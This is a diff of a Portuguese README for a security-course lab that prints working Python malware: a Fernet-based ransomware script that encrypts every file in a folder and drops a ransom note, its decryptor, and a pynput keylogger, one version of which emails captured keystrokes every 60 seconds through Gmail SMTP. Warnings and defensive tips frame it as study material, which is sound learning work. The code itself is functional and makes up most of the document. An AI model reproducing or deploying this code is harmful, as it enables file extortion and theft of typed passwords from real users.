@@ -1,17 +1,28 @@
-```markdown
-# Simulação Educacional de Ransomware e Keylogger em Python 
+# Lab: Análise de Ransomware e Keylogger (simulação educacional)
 
-## Entendendo o Desafio
+Projeto de estudo que fiz no curso de segurança da **DIO**. A proposta foi entender, na prática e em ambiente controlado, como duas ameaças clássicas funcionam por dentro: **ransomware** (sequestro de dados por criptografia) e **keylogger** (captura do que é digitado). O objetivo aqui não é atacar nada. É aprender como esses ataques agem justamente pra saber detectar, mitigar e defender.
 
-Chegou a hora de colocar em prática todo o conhecimento que absorvi ao longo das aulas!
-🚀Este projeto é a minha oportunidade de experimentar, compreender e documentar o funcionamento na pratica com os simulados com Python, em um ambiente 100% controlado e com fins educacionais.
+> ### ⚠️ Aviso importante
+> Todo o conteúdo deste repositório é **educacional** e foi executado em **ambiente isolado e controlado**, sobre arquivos de teste criados só pra isso.
+> - Não existe payload real, servidor de comando (C2), alvo externo, nem qualquer link que infecte alguém.
+> - As credenciais nos exemplos são **placeholders**. Nunca coloque e-mail ou senha reais em código, muito menos em repositório público.
+> - Rodar código desse tipo fora de um laboratório isolado é irresponsável e pode ser crime. Não faça isso.
 
-A ideia foi implementar e registrar detalhadamente os exemplos apresentados no curso: Ransomware e Keylogger.
-Esses exercícios mostraram, na prática, como essas ameaças digitais funcionam, como capturam ou sequestram dados, e principalmente como podemos detectar, mitigar e nos proteger delas no mundo real.
+## Objetivo do estudo
 
-```
-## Parte 1: Ransomware iniciando a criptografia dos dados
+Reproduzir e documentar, passo a passo, os exemplos apresentados no curso, pra fixar como cada ameaça opera por dentro. No final eu reúno as boas práticas de proteção que tirei do exercício, que no fundo é o que interessa: usar o conhecimento ofensivo pra melhorar a defesa.
 
+## Ambiente
+
+- Linguagem: **Python 3**
+- Bibliotecas: `cryptography` (Fernet) e `pynput`
+- Execução: máquina isolada, sobre uma pasta `test_files/` com arquivos descartáveis criados só pro teste
+
+---
+
+## Parte 1: Ransomware, criptografando os dados
+
+```python
 from cryptography.fernet import Fernet
 import os
 
@@ -42,8 +53,8 @@ def encontrar_arquivos(diretorio):
 
 def criar_mensagem_resgate():
     with open("LEIA_ISSO.txt", "w") as f:
-        f.write("Seus arquivos foram criptografados (simulação de aula)!\n")
-        f.write("Este é apenas um exemplo educacional.\n")
+        f.write("Seus arquivos foram criptografados (simulacao de aula)!\n")
+        f.write("Este e apenas um exemplo educacional.\n")
         f.write("NUNCA execute scripts assim fora de ambiente seguro!\n")
 
 def main():
@@ -53,27 +64,21 @@ def main():
     for arquivo in arquivos:
         criptografar_arquivo(arquivo, chave)
     criar_mensagem_resgate()
-    print("Simulação executada! Arquivos criptografados.")
+    print("Simulacao executada! Arquivos criptografados.")
 
 if __name__ == "__main__":
     main()
-
-    
-
-## Explicando o código
 ```
-Neste código, inicialmente gero uma chave de criptografia segura e a salvo em um arquivo para uso posterior.
-Depois, carrego essa chave para ser utilizada na criptografia dos arquivos.
 
-A função `encontrar_arquivos` percorre o diretório de testes e reúne todos os arquivos que serão criptografados, exceto o próprio script e chave para evitar problemas.
+**Como funciona:** primeiro eu gero uma chave de criptografia segura e salvo num arquivo pra usar depois. A função `encontrar_arquivos` varre a pasta de testes e junta tudo que vai ser cifrado, deixando de fora o próprio script e a chave pra não quebrar o processo. Cada arquivo é lido, criptografado com a chave (Fernet, que é simétrico) e reescrito já cifrado. No fim, uma mensagem de resgate educativa é criada, imitando o comportamento de um ransomware de verdade.
 
-Em seguida, cada arquivo encontrado é aberto, seu conteúdo é criptografado usando a chave e então sobrescrito com o conteúdo cifrado.
+![Execução da criptografia](IMAGES/01-criptografia.png)
 
-Por fim, uma mensagem de resgate educativa é criada, simulando o comportamento de um ransomware, e uma confirmação é exibida no console.
+---
 
-```
-## Parte 2: Ransomware iniciando a descriptografia dos dados
+## Parte 2: Ransomware, descriptografando os dados
 
+```python
 from cryptography.fernet import Fernet
 import os
 
@@ -106,20 +111,17 @@ def main():
 
 if __name__ == "__main__":
     main()
-
-## Explicando o código
 ```
-Aqui, a chave previamente gerada e salva é carregada para realizar a descriptografia.
 
-Utilizando a mesma lógica de busca de arquivos, encontro todos os arquivos que haviam sido criptografados.
+**Como funciona:** aqui eu carrego a mesma chave gerada na Parte 1 e faço o caminho inverso. Uso a mesma lógica de busca pra achar os arquivos que tinham sido cifrados, leio o conteúdo criptografado e reverto ao original, reescrevendo cada arquivo. É o que, num caso real, só seria possível com a chave em mãos, e é exatamente por isso que backup importa tanto.
 
-Cada arquivo é aberto, seu conteúdo cifrado é lido e, usando a chave, é revertido ao estado original, sobrescrevendo o arquivo com os dados restaurados.
+![Execução da descriptografia](IMAGES/02-descriptografia.png)
 
-Ao final, uma mensagem confirma a restauração bem sucedida dos arquivos.
+---
 
-```
-## Parte 3: Keylogger iniciando a captura do teclado do usuário para obter os dados
+## Parte 3: Keylogger, capturando o teclado
 
+```python
 from pynput import keyboard
 
 IGNORAR = {
@@ -156,46 +158,44 @@ def on_press(key):
 
 with keyboard.Listener(on_press=on_press) as listener:
     listener.join()
-
-## Explicando o código
 ```
-Este código cria um keylogger simples que registra teclas digitadas em um arquivo log.txt.
-A função on_press grava o caractere normal, ou, se a tecla for especial, escreve uma representação textual.
-Teclas definidas em IGNORAR são ignoradas para evitar registro de modificadores como Shift ou Ctrl.
 
-```
-## Parte 4: Keylogger Recebendo por email as informações obtidas com a captura dos dados obtidas pelo teclado do usuário.
+**Como funciona:** um keylogger simples que grava as teclas digitadas num arquivo `log.txt`. A função `on_press` escreve o caractere normal ou, se for uma tecla especial, uma representação em texto. As teclas do conjunto `IGNORAR` (Shift, Ctrl e afins) ficam de fora pra não poluir o registro.
 
+![Criando o keylogger](IMAGES/03-keylogger.png)
+
+---
+
+## Parte 4: Keylogger enviando os dados por e-mail
+
+```python
 from pynput import keyboard
 import smtplib
 from email.mime.text import MIMEText
 from threading import Timer
 
 log = ""
-EMAIL_ORIGEM = "SEU_EMAIL@gmail.com"
-EMAIL_DESTINO = "SEU_EMAIL@gmail.com"
-SENHA_EMAIL = "SUA_SENHA_DE_APP"
+EMAIL_ORIGEM = "SEU_EMAIL@gmail.com"       # placeholder, nunca use credencial real
+EMAIL_DESTINO = "EMAIL_DESTINO@gmail.com"  # placeholder
+SENHA_EMAIL = "SUA_SENHA_DE_APP"           # placeholder, jamais em codigo publico
 
 def enviar_email():
     global log
     if log:
         msg = MIMEText(log)
-        msg['Subject'] = "dados capturados"
-        msg['From'] = EMAIL_ORIGEM
-        msg['To'] = EMAIL_DESTINO
-
-   try:
-        server = smtplib.SMTP("smtp.gmail.com", 587)
-        server.starttls()
-        server.login(EMAIL_ORIGEM, SENHA_EMAIL)
-        server.send_message(msg)
-        server.quit()
+        msg["Subject"] = "dados capturados"
+        msg["From"] = EMAIL_ORIGEM
+        msg["To"] = EMAIL_DESTINO
+        try:
+            server = smtplib.SMTP("smtp.gmail.com", 587)
+            server.starttls()
+            server.login(EMAIL_ORIGEM, SENHA_EMAIL)
+            server.send_message(msg)
+            server.quit()
         except Exception as e:
-        print("Erro ao enviar:", e)
-
-  log = ""
-
-  Timer(60, enviar_email).start()
+            print("Erro ao enviar:", e)
+        log = ""
+    Timer(60, enviar_email).start()
 
 def on_press(key):
     global log
@@ -209,38 +209,36 @@ def on_press(key):
         elif key == keyboard.Key.backspace:
             log += "[<]"
 
-
 listener = keyboard.Listener(on_press=on_press)
 listener.start()
 
 enviar_email()
 
 listener.join()
-
-
-
-## Explicando o código
-```
-Este código captura teclas digitadas, armazena em log e envia seu conteúdo por e-mail a cada 60 segundos via SMTP do Gmail.
-A função on_press registra caracteres normais e mapeia algumas teclas especiais para representações legíveis.
-O listener captura as teclas continuamente, enquanto enviar_email dispara o envio periódico e limpa o log após cada envio.
-
 ```
 
-## Dicas rápidas para se proteger de ransomware e keyloggers
+**Como funciona:** a mesma captura da Parte 3, só que agora o conteúdo do `log` é enviado por e-mail a cada 60 segundos, via SMTP do Gmail, e o registro é limpo depois de cada envio. É esse envio para fora (a exfiltração) que caracteriza a parte mais perigosa de um keylogger real.
 
-Depois desse estudo, quero compartilhar o que aprendi pra ajudar todo mundo a evitar dores de cabeça com esses ataques:
+> As credenciais acima são **placeholders**. No exercício em si eu usei uma conta de teste isolada, mas mantê-las no repositório é má prática, então troquei tudo por marcadores.
 
-- Tenha um antivírus bom e sempre atualizado, ele ajuda a bloquear vírus e malwares.
-- Ative o firewall pra controlar o que entra e sai do seu computador.
-- Só rode programas e arquivos que você confia, e, se tiver dúvida, use um ambiente seguro (sandbox).
-- Faça backups regulares dos seus arquivos importantes e guarde eles longe do computador, tipo num HD externo.
-- Fique esperto e não clique em links ou abra anexos estranhos, isso é regra básica!
-- Mantenha o sistema e todos os programas atualizados, assim evita falhas que os hackers exploram.
-- Use senhas fortes e diferentes pra cada conta, principalmente as mais importantes.
+![Funcionamento por e-mail](IMAGES/04-keylogger-email.png)
 
-Seguindo isso, você já coloca uma boa trava contra esses ataques. Segurança sempre depende da gente também, então fique ligado!
+---
 
+## O que eu tiro disso: como se proteger
 
+Estudar como o ataque funciona só vale a pena se vira defesa. As boas práticas que reforcei com esse lab:
 
+- Mantenha um **antivírus** bom e atualizado, ele ajuda a barrar boa parte de vírus e malwares.
+- Deixe o **firewall** ativo pra controlar o que entra e sai da máquina.
+- Só rode programas e arquivos de origem confiável. Na dúvida, use um ambiente isolado (sandbox ou VM).
+- Faça **backups** regulares dos arquivos importantes e guarde longe da máquina (HD externo, nuvem). Contra ransomware, backup é a melhor defesa.
+- Desconfie de links e anexos estranhos. A maioria dos ataques começa por aí.
+- Mantenha **sistema e programas atualizados**, pra fechar as falhas que os atacantes exploram.
+- Use **senhas fortes e diferentes** por conta, e ative verificação em duas etapas onde der.
 
+Segurança também depende do comportamento da gente. Entender o outro lado é o que ajuda a não cair.
+
+---
+
+> Repositório de estudo, sem fins comerciais. Feito durante o curso de segurança da DIO.
